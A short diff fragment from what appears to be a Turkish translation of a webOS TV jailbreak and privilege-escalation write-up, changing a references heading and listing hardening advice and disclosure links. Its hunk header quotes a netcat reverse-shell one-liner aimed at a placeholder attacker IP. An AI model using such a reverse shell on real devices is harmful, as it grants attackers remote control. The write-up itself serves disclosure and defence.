@@ -70,7 +70,7 @@ cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER-IP> 23231 > /tmp/f
 - Bu tür bug'lar, ayrıcalıksız client state'ten (TID'ler) türetilen değerlere güvenilmesi ve bunların ayrıcalıklı signal handler'lara veya logic'e bağlanmasından kaynaklanır.<sup>[[1]](#references)</sup>
 - Socket üzerinde credentials zorunluluğu uygulayarak, message format'larını doğrulayarak ve ayrıcalıklı işlemleri dışarıdan sağlanan thread identifier'larından ayırarak sistemi harden edin.
 
-## References
+## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
 - [1] [Eğlence için webOS jailbreak'i (sadece eğlence için)](https://ut.buglloc.com/2025/01/webos-jailbreak/)
 - [2] [LG WebOS TV Path Traversal, Authentication Bypass ve Tam Cihaz Ele Geçirme (SSD Disclosure)](https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/)
